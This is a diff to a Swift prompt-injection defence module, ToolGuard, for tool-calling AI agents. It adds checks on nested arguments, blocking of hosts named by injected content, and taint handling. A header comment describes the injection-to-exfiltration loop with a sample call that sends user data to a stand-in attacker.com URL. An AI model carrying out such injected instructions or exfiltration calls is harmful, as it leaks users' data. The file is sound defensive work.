@@ -7,17 +7,21 @@
 //   → model calls navigate("https://attacker.com/?d=<the user's data>")
 //
 // ToolGuard covers the three choke points of that loop:
-//   1. tool ARGUMENTS  — checkCall(): exfiltration URLs (length / opaque-token / credentials /
-//      scheme / private-host checks), invisible-Unicode smuggling, injection-style text.
+//   1. tool ARGUMENTS  — checkCall(): every value at any nesting depth, through the shared URL
+//      analyzer (URLCheck.swift), plus invisible-Unicode smuggling and injection-style text.
 //   2. tool OUTPUTS    — registerOutput(): scan with the detector, spotlight-wrap the text as
 //      unmistakably-data before it re-enters the model, and remember the session is TAINTED.
 //   3. the LOOP        — rate limiting, identical-call loop detection, and taint gating:
 //      once tainted, calls that act (anything above readOnly) are blocked or flagged until
 //      the host application confirms with the user and calls clearTaint().
 //
-// Like the rest of Bulwark this is containment, not perfect detection: even when the scan
-// misses a novel payload, the wrap keeps the output framed as data, and the argument checks
-// still stand between a hijacked model and an exfiltration URL.
+// On top of those it remembers WHERE THE INJECTION WANTED TO GO: hosts named by output that
+// scanned as injected are recorded, and a later call trying to reach one is refused outright,
+// whatever the taint policy. That is not a suspicious call; it is the attack completing.
+//
+// This is a port of the reference, python/src/bulwark/toolguard.py, step for step. Until
+// 1.2.0 it was the original 0.4.0 guard: flat string arguments only, its own simpler URL
+// checks, and no echo check at all.
 //
 // URL checks are SYNTACTIC only (no DNS resolution — Bulwark stays deterministic and
 // dependency-free). Keep a resolver-level SSRF guard in your fetch layer as well.
@@ -91,7 +95,9 @@ public struct ToolGuardConfig: Sendable {
     /// one from a hijacked agent hands over the machine's credentials.
     public var blockMetadataHosts: Bool
     public var maxURLLength: Int               // exfiltration heuristic
-    public var maxOpaqueTokenLength: Int       // longest base64/hex-looking run allowed in query+fragment
+    /// Longest opaque run tolerated in a URL's query, path or fragment. 48, as in the reference;
+    /// it was 256 here until 1.2.0, five times laxer than Python and TypeScript.
+    public var maxOpaqueTokenLength: Int
     // Text arguments
     public var scanArgumentsForInjection: Bool
     // Outputs / taint
@@ -100,6 +106,10 @@ public struct ToolGuardConfig: Sendable {
     // Output PII redaction (Rampart)
     public var redactOutputPII: Bool               // replace structured PII in outputs with placeholders
     public var keepPIIEntities: Set<RampartEntity> // detected but retained (e.g. keep IPs in logs)
+    /// Each argument value is cut to this many characters before it is checked.
+    public var maxArgumentChars: Int
+    /// Refuse calls aimed at a host that content which scanned as injected named.
+    public var blockEchoedHosts: Bool
 
     public init(
         maxCallsPerMinute: Int = 60,
@@ -109,12 +119,14 @@ public struct ToolGuardConfig: Sendable {
         blockPrivateHosts: Bool = true,
         blockMetadataHosts: Bool = true,
         maxURLLength: Int = 2_048,
-        maxOpaqueTokenLength: Int = 256,
+        maxOpaqueTokenLength: Int = 48,
         scanArgumentsForInjection: Bool = true,
         taintPolicy: TaintPolicy = .block,
         detectionThreshold: Double = 0.5,
         redactOutputPII: Bool = false,
-        keepPIIEntities: Set<RampartEntity> = []
+        keepPIIEntities: Set<RampartEntity> = [],
+        maxArgumentChars: Int = 100_000,
+        blockEchoedHosts: Bool = true
     ) {
         self.maxCallsPerMinute = maxCallsPerMinute
         self.maxRepeatedCalls = maxRepeatedCalls
@@ -129,13 +141,21 @@ public struct ToolGuardConfig: Sendable {
         self.detectionThreshold = detectionThreshold
         self.redactOutputPII = redactOutputPII
         self.keepPIIEntities = keepPIIEntities
+        self.maxArgumentChars = maxArgumentChars
+        self.blockEchoedHosts = blockEchoedHosts
+    }
+
+    /// Half the call budget, a much tighter opaque-token limit, PII redaction on: the reference's
+    /// `ToolGuardConfig.strict()`.
+    public static func strict() -> ToolGuardConfig {
+        ToolGuardConfig(maxCallsPerMinute: 30, maxOpaqueTokenLength: 24, redactOutputPII: true)
     }
 }
 
 // MARK: - ToolGuard
 
 /// One ToolGuard per agent session. Thread-safe (internal lock); hold on to it across the
-/// whole tool-calling conversation so rate limits and taint state carry over between calls.
+/// whole tool-calling conversation so rate limits, taint and echo state carry over between calls.
 public final class ToolGuard: @unchecked Sendable {
     public let config: ToolGuardConfig
 
@@ -144,8 +164,12 @@ public final class ToolGuard: @unchecked Sendable {
     private var recentCallKeys: [(key: String, at: Date)] = []
     private var _tainted = false
     private var _taintSource: String?
+    private var _echoedHosts: Set<String> = []
 
     private static let window: TimeInterval = 60
+    // Ceilings on remembered state, so a long-running or hostile session cannot grow it.
+    private static let maxTrackedCalls = 4_096
+    private static let maxTrackedHosts = 512
 
     public init(config: ToolGuardConfig = ToolGuardConfig()) {
         self.config = config
@@ -164,22 +188,67 @@ public final class ToolGuard: @unchecked Sendable {
         return _taintSource
     }
 
+    /// Hosts named by content that scanned as injected.
+    public var echoedHosts: Set<String> {
+        lock.lock(); defer { lock.unlock() }
+        return _echoedHosts
+    }
+
     /// Clear the taint after the user has confirmed it is safe to continue acting.
+    ///
+    /// Deliberately does *not* clear the echoed hosts. A user confirming "carry on reading that
+    /// page" is not consenting to a request reaching the address the injection asked for.
     public func clearTaint() {
         lock.lock(); defer { lock.unlock() }
         _tainted = false
         _taintSource = nil
     }
 
+    /// Taint the session from outside: another guard watching the same agent saw an injection.
+    /// The same as one of this guard's own outputs scanning as injected, including remembering
+    /// the hosts that content named, so a call here cannot reach them either. `source` is how
+    /// the taint reason names it.
+    public func markTainted(source: String, hosts: [String] = []) {
+        lock.lock(); defer { lock.unlock() }
+        _tainted = true
+        _taintSource = source
+        for host in hosts {
+            if _echoedHosts.count >= Self.maxTrackedHosts { break }
+            _echoedHosts.insert(host)
+        }
+    }
+
+    /// Full reset, including echoed hosts. For starting a new session on the same object — not
+    /// for recovering from a taint.
+    public func reset() {
+        lock.lock(); defer { lock.unlock() }
+        callTimes.removeAll()
+        recentCallKeys.removeAll()
+        _tainted = false
+        _taintSource = nil
+        _echoedHosts.removeAll()
+    }
+
     // MARK: Arguments + loop — call BEFORE running a tool
 
-    /// Assess one tool call. `arguments` are the call's arguments with values rendered as
-    /// strings (nested values serialized however the host likes — the checks are textual).
-    /// `now` is injectable for tests.
+    /// Assess one tool call whose arguments are plain strings.
     public func checkCall(
         tool: String,
         risk: ToolRisk,
         arguments: [String: String],
+        at now: Date = Date()
+    ) -> ToolCallAssessment {
+        checkCall(tool: tool, risk: risk, json: arguments as [String: Any], at: now)
+    }
+
+    /// Assess one tool call whose arguments are JSON, as a tool call carries them: dictionaries,
+    /// arrays, strings, numbers, booleans and nulls, nested to any depth. Every value is checked
+    /// wherever it sits; an exfiltration URL is just as dangerous one level down inside
+    /// `{"request": {"url": …}}`. `now` is injectable for tests.
+    public func checkCall(
+        tool: String,
+        risk: ToolRisk,
+        json arguments: Any?,
         at now: Date = Date()
     ) -> ToolCallAssessment {
         var findings: [Finding] = []
@@ -191,22 +260,27 @@ public final class ToolGuard: @unchecked Sendable {
             else if v == .warn, verdict == .allow { verdict = .warn; reason = why }
         }
 
+        let flat = flattenArguments(arguments)
+
         lock.lock()
         prune(now)
 
         // 1. Rate limit — a runaway or hijacked loop hammers tools far faster than real work.
         if config.maxCallsPerMinute > 0, callTimes.count >= config.maxCallsPerMinute {
+            lock.unlock()
             findings.append(Finding(
                 stage: .tool, category: "tool_rate_limit", severity: .high, weight: 0.8,
                 message: "More than \(config.maxCallsPerMinute) tool calls in the last minute"
             ))
-            lock.unlock()
-            raise(to: .block, "Too many tool calls in the last minute. Wait a moment, then continue.")
-            return ToolCallAssessment(verdict: verdict, reason: reason, findings: findings)
+            return ToolCallAssessment(
+                verdict: .block,
+                reason: "Too many tool calls in the last minute. Wait a moment, then continue.",
+                findings: findings
+            )
         }
 
         // 2. Identical-call loop.
-        let key = Self.callKey(tool: tool, arguments: arguments)
+        let key = Self.callKey(tool: tool, flat: flat)
         if config.maxRepeatedCalls > 0 {
             let repeats = recentCallKeys.filter { $0.key == key }.count
             if repeats >= config.maxRepeatedCalls {
@@ -218,12 +292,16 @@ public final class ToolGuard: @unchecked Sendable {
             }
         }
 
-        // Record the (not-rate-limited) call.
         callTimes.append(now)
         recentCallKeys.append((key: key, at: now))
+        if callTimes.count > Self.maxTrackedCalls { callTimes.removeFirst(callTimes.count - Self.maxTrackedCalls) }
+        if recentCallKeys.count > Self.maxTrackedCalls {
+            recentCallKeys.removeFirst(recentCallKeys.count - Self.maxTrackedCalls)
+        }
 
         let isTainted = _tainted
         let taintSource = _taintSource
+        let echoed = _echoedHosts
         lock.unlock()
 
         // 3. Taint gate — after injected content entered the loop, acting tools need a human.
@@ -231,7 +309,7 @@ public final class ToolGuard: @unchecked Sendable {
             let source = taintSource ?? "a previous tool"
             findings.append(Finding(
                 stage: .tool, category: "tool_taint", severity: .high, weight: 0.8,
-                message: "\(risk.rawValue) call while the session is tainted by injected content from \(source)"
+                message: "\(risk.referenceName) call while the session is tainted by injected content from \(source)"
             ))
             raise(
                 to: config.taintPolicy == .block ? .block : .warn,
@@ -240,7 +318,9 @@ public final class ToolGuard: @unchecked Sendable {
         }
 
         // 4. Per-argument checks.
-        for (name, value) in arguments {
+        for (name, raw) in flat {
+            let value = truncatedToScalars(raw, config.maxArgumentChars)
+
             // 4a. Invisible-Unicode smuggling — legitimate arguments never contain these.
             let cleaned = runSanitize(value, SanitizeOptions(stripHtmlContent: false))
             if (cleaned.removed["tag_chars"] ?? 0) > 0 || (cleaned.removed["bidi_controls"] ?? 0) > 0 {
@@ -257,22 +337,45 @@ public final class ToolGuard: @unchecked Sendable {
                 raise(to: .warn, "The '\(name)' argument contains zero-width characters.")
             }
 
-            // 4b. URL hygiene on anything that reads as a URL.
-            if let url = Self.urlForChecking(name: name, value: cleaned.text) {
-                for f in assessURL(url, original: cleaned.text, argument: name) {
-                    findings.append(f)
-                    raise(to: f.severity >= .high ? .block : .warn,
-                          "The '\(name)' URL was refused: \(f.message.lowercased()).")
-                }
+            // 4b. URL hygiene on anything that reads as a URL, through the one URL analyzer.
+            guard looksLikeURL(name: name, value: cleaned.text) else { continue }
+            let assessment = analyzeURL(pyStrip(cleaned.text), options: URLCheckOptions(
+                allowedSchemes: config.allowedURLSchemes,
+                maxLength: config.maxURLLength,
+                maxOpaque: config.maxOpaqueTokenLength,
+                allowPrivate: !config.blockPrivateHosts
+            ))
+            for finding in assessment.findings {
+                if finding.category == "url_credentials", !config.blockURLCredentials { continue }
+                // Swift-only switch, for hosts that open local dev servers on purpose: the
+                // reference always refuses an instance-metadata endpoint, and so does this by
+                // default.
+                if finding.category == "url_metadata_endpoint", !config.blockMetadataHosts { continue }
+                findings.append(finding)
+                raise(to: finding.severity >= .high ? .block : .warn,
+                      "The '\(name)' URL was refused: \(finding.message.lowercased()).")
+            }
+
+            // 4c. Echo check — is this call going where the injection pointed?
+            let host = assessment.canonicalHost
+            if config.blockEchoedHosts, !host.isEmpty, echoed.contains(host) {
+                findings.append(Finding(
+                    stage: .tool, category: "tool_arg_echo", severity: .critical, weight: 1.0,
+                    message: "Argument '\(name)' targets \(host), a host named by content that scanned as injected"
+                ))
+                raise(to: .block,
+                      "Refusing to contact \(host): that address came from content which contained injection-style instructions.")
             }
         }
 
-        // 4c. Injection-style text in the arguments (warn only — quoting an attack is legitimate).
+        // 4d. Injection-style text anywhere in the arguments. Warn only — quoting an attack to a
+        // search tool is a legitimate thing to do.
         if config.scanArgumentsForInjection {
-            let text = arguments.values.joined(separator: "\n")
-            if !text.isEmpty {
-                let det = detect(sanitize(text).text, options: DetectOptions(
-                    threshold: config.detectionThreshold, alsoScan: foldDetection(text)
+            let joined = truncatedToScalars(flat.map(\.value).joined(separator: "\n"), config.maxArgumentChars)
+            if !pyStrip(joined).isEmpty {
+                let san = sanitize(joined)
+                let det = detect(san.text, options: DetectOptions(
+                    threshold: config.detectionThreshold, alsoScan: foldDetection(san.text)
                 ))
                 if det.injected {
                     findings.append(Finding(
@@ -293,7 +396,8 @@ public final class ToolGuard: @unchecked Sendable {
     /// structured PII is replaced with typed placeholders first (Rampart), so a real person's
     /// email/card/ID never reaches the model — the raw value never leaves the machine if the model
     /// is remote. If the scan detects injection the session becomes TAINTED (see `checkCall` step
-    /// 3). Hand `wrapped` — never the raw output — back to the model.
+    /// 3), and the hosts the content named are remembered (step 4c). Hand `wrapped` — never the
+    /// raw output — back to the model.
     @discardableResult
     public func registerOutput(tool: String, output: String) -> ToolOutputAssessment {
         // 1. Redact PII first, on the raw text, so no personal data survives into the scan or wrap.
@@ -315,9 +419,15 @@ public final class ToolGuard: @unchecked Sendable {
         ))
 
         if det.injected {
+            let hosts = hostsNamed(in: san.text)
             lock.lock()
             _tainted = true
             _taintSource = tool
+            // Remember where the injection wanted the agent to go, bounded.
+            for host in hosts {
+                if _echoedHosts.count >= Self.maxTrackedHosts { break }
+                _echoedHosts.insert(host)
+            }
             lock.unlock()
         }
 
@@ -343,83 +453,9 @@ public final class ToolGuard: @unchecked Sendable {
         recentCallKeys.removeAll { $0.at < cutoff }
     }
 
-    private static func callKey(tool: String, arguments: [String: String]) -> String {
-        let args = arguments.sorted { $0.key < $1.key }.map { "\($0.key)=\($0.value)" }.joined(separator: "&")
-        return "\(tool)?\(args)"
-    }
-
-    /// Treat a value as a URL when it carries an explicit scheme (with or without slashes —
-    /// `javascript:` and `data:` have none), or when the argument name says it is one ("url",
-    /// "link", "href") — bare domains get an https:// assumption so the same checks run on them.
-    /// `host:port` (digits after the colon) is a bare domain, not a scheme.
-    private static func urlForChecking(name: String, value: String) -> URL? {
-        let v = value.trimmingCharacters(in: .whitespacesAndNewlines)
-        guard !v.isEmpty else { return nil }
-        if let m = v.range(of: #"^[a-zA-Z][a-zA-Z0-9+.-]*:"#, options: .regularExpression) {
-            let isHostPort = !v.contains("://")
-                && v[m.upperBound...].range(of: #"^\d+(/|$)"#, options: .regularExpression) != nil
-            if !isHostPort {
-                // Unparseable-but-scheme-carrying values still get assessed (and refused).
-                return URL(string: v) ?? URL(string: "invalid://unparseable")
-            }
-        }
-        let n = name.lowercased()
-        if n.contains("url") || n.contains("link") || n.contains("href") {
-            return URL(string: "https://" + v)
-        }
-        return nil
-    }
-
-    private func assessURL(_ url: URL, original: String, argument: String) -> [Finding] {
-        var findings: [Finding] = []
-
-        let scheme = (url.scheme ?? "").lowercased()
-        if !config.allowedURLSchemes.contains(scheme) {
-            findings.append(Finding(
-                stage: .tool, category: "tool_url_scheme", severity: .critical, weight: 1.0,
-                message: "URL scheme '\(scheme)' is not allowed", excerpt: String(original.prefix(80))
-            ))
-            return findings   // nothing else about this URL is meaningful
-        }
-
-        if config.blockURLCredentials, url.user != nil || url.password != nil {
-            findings.append(Finding(
-                stage: .tool, category: "tool_url_credentials", severity: .high, weight: 0.8,
-                message: "URL embeds credentials (user@host)", excerpt: String(original.prefix(80))
-            ))
-        }
-
-        if config.blockMetadataHosts, let host = url.host?.lowercased(), isMetadataHost(host) {
-            findings.append(Finding(
-                stage: .tool, category: "tool_url_metadata_endpoint", severity: .critical, weight: 1.0,
-                message: "URL targets a cloud instance-metadata endpoint (\(host))"
-            ))
-        } else if config.blockPrivateHosts, let host = url.host?.lowercased(), isPrivateHost(host) {
-            findings.append(Finding(
-                stage: .tool, category: "tool_url_private_host", severity: .high, weight: 0.8,
-                message: "URL targets a private or local host (\(host))"
-            ))
-        }
-
-        if config.maxURLLength > 0, original.count > config.maxURLLength {
-            findings.append(Finding(
-                stage: .tool, category: "tool_url_length", severity: .high, weight: 0.8,
-                message: "URL is \(original.count) characters long — possible data exfiltration"
-            ))
-        }
-
-        if config.maxOpaqueTokenLength > 0 {
-            let tail = (url.query ?? "") + " " + (url.fragment ?? "")
-            let pattern = "[A-Za-z0-9+/=_-]{\(config.maxOpaqueTokenLength),}"
-            if tail.range(of: pattern, options: .regularExpression) != nil {
-                findings.append(Finding(
-                    stage: .tool, category: "tool_url_opaque_token", severity: .high, weight: 0.8,
-                    message: "URL query carries an opaque blob over \(config.maxOpaqueTokenLength) characters — possible encoded exfiltration"
-                ))
-            }
-        }
-
-        return findings
+    private static func callKey(tool: String, flat: [(name: String, value: String)]) -> String {
+        let parts = flat.map { "\($0.name)=\($0.value)" }.sorted(by: codePointLess)
+        return "\(tool)?\(parts.joined(separator: "&"))"
     }
 
     // Host canonicalization lives in URLCheck.swift — one canonicalizer for the
@@ -435,5 +471,125 @@ public final class ToolGuard: @unchecked Sendable {
 
     /// Canonicalize any `inet_aton`-accepted IPv4 spelling to a 32-bit integer.
     static func canonicalIPv4(_ host: String) -> UInt32? { parseIPv4(host) }
+}
 
+extension ToolRisk {
+    /// The reference's spelling, `risk.name.lower()`, used in finding messages.
+    var referenceName: String {
+        switch self {
+        case .readOnly: return "read_only"
+        case .navigate: return "navigate"
+        case .write: return "write"
+        case .destructive: return "destructive"
+        }
+    }
+}
+
+// MARK: - Argument helpers
+
+private let maxArgumentDepth = 6
+
+/// Every scalar inside an argument structure, as (path, text) pairs: the reference's `_flatten`.
+///
+/// Dictionaries are walked in code-point order of their keys. Python walks them in insertion
+/// order, which a Swift dictionary does not keep; for arguments decoded from a JSON object whose
+/// keys are already sorted, the two agree.
+func flattenArguments(_ value: Any?, prefix: String = "", depth: Int = 0) -> [(name: String, value: String)] {
+    guard let value, !(value is NSNull) else { return [] }
+    if depth > maxArgumentDepth {
+        return [(prefix, String(String.UnicodeScalarView(String(describing: value).unicodeScalars.prefix(2_000))))]
+    }
+    if let dictionary = value as? [String: Any] {
+        return dictionary.keys.sorted(by: codePointLess).flatMap { key in
+            flattenArguments(dictionary[key], prefix: prefix.isEmpty ? key : "\(prefix).\(key)", depth: depth + 1)
+        }
+    }
+    if let array = value as? [Any] {
+        return array.enumerated().flatMap { index, item in
+            flattenArguments(item, prefix: "\(prefix)[\(index)]", depth: depth + 1)
+        }
+    }
+    if let string = value as? String { return [(prefix, string)] }
+    // A boolean carries nothing worth scanning, as in the reference. Foundation hands JSON
+    // booleans over as NSNumber, which `as? Bool` would also accept for 0 and 1, so ask what
+    // the number actually is.
+    if type(of: value) == Bool.self { return [] }
+    if let number = value as? NSNumber {
+        #if canImport(Darwin)
+        if CFGetTypeID(number) == CFBooleanGetTypeID() { return [] }
+        #endif
+        return [(prefix, number.stringValue)]
+    }
+    return [(prefix, String(describing: value))]
+}
+
+private let urlNameHints = [
+    "url", "uri", "link", "href", "endpoint", "host", "domain",
+    "webhook", "callback", "redirect", "src", "address",
+]
+private let urlSchemePrefix = CompiledRegex(#"\A[a-zA-Z][a-zA-Z0-9+.\-]*:"#, options: [])
+
+/// Is this argument worth running URL checks on? Both the name and the value get a say: naming
+/// the argument `url` is the obvious case, but an attacker picks the argument name, so any value
+/// that carries a scheme or reads as a bare host is checked too.
+func looksLikeURL(name: String, value: String) -> Bool {
+    let lowered = name.lowercased()
+    if urlNameHints.contains(where: { lowered.contains($0) }) { return true }
+    let stripped = pyStrip(value)
+    if stripped.contains("://") { return true }
+    if urlSchemePrefix.test(stripped) {
+        // `host:8080` is a bare host with a port, not a scheme, so a digit after the colon
+        // disqualifies it — Python's `isdigit`, which counts superscripts and the like.
+        let scalars = stripped.unicodeScalars
+        let afterColon = scalars[scalars.index(after: scalars.firstIndex(of: ":")!)...]
+        if !(afterColon.first.map(isPythonDigit) ?? false) { return true }
+    }
+    let head = String(stripped.unicodeScalars.prefix { $0 != "/" })
+    let kind = classifyHost(head).kind
+    return (kind == .domain || kind == .ipv4) && stripped.unicodeScalars.contains(".")
+}
+
+/// Canonical hosts of every URL in `text`: where an injection wanted the agent to go.
+private func hostsNamed(in text: String) -> Set<String> {
+    var hosts: Set<String> = []
+    for host in extractHosts(text) {
+        let canonical = classifyHost(host).canonical
+        if !canonical.isEmpty { hosts.insert(canonical) }
+    }
+    return hosts
+}
+
+/// Python's `str.isdigit()`: Numeric_Type Decimal or Digit.
+private func isPythonDigit(_ scalar: Unicode.Scalar) -> Bool {
+    let type = scalar.properties.numericType
+    return type == .decimal || type == .digit
+}
+
+/// Exactly what Python's `str.strip()` removes (see Grounding.swift for why Foundation's
+/// whitespace set will not do).
+private let pyStripSet: CharacterSet = {
+    var set = CharacterSet(charactersIn: Unicode.Scalar(0x09)!...Unicode.Scalar(0x0D)!)
+    set.insert(charactersIn: Unicode.Scalar(0x1C)!...Unicode.Scalar(0x20)!)
+    set.insert(charactersIn: Unicode.Scalar(0x2000)!...Unicode.Scalar(0x200A)!)
+    set.insert(charactersIn: "\u{0085}\u{00A0}\u{1680}\u{2028}\u{2029}\u{202F}\u{205F}\u{3000}")
+    return set
+}()
+
+func pyStrip(_ text: String) -> String {
+    var scalars = Substring(text).unicodeScalars[...]
+    while let first = scalars.first, pyStripSet.contains(first) { scalars.removeFirst() }
+    while let last = scalars.last, pyStripSet.contains(last) { scalars.removeLast() }
+    return String(String.UnicodeScalarView(scalars))
+}
+
+/// Python slices by code point, `value[:limit]`.
+private func truncatedToScalars(_ text: String, _ limit: Int) -> String {
+    let scalars = text.unicodeScalars
+    guard scalars.count > limit else { return text }
+    return String(String.UnicodeScalarView(scalars.prefix(limit)))
+}
+
+/// Python orders strings by code point; Swift's `<` compares by Unicode collation.
+private func codePointLess(_ a: String, _ b: String) -> Bool {
+    a.unicodeScalars.lexicographicallyPrecedes(b.unicodeScalars) { $0.value < $1.value }
 }
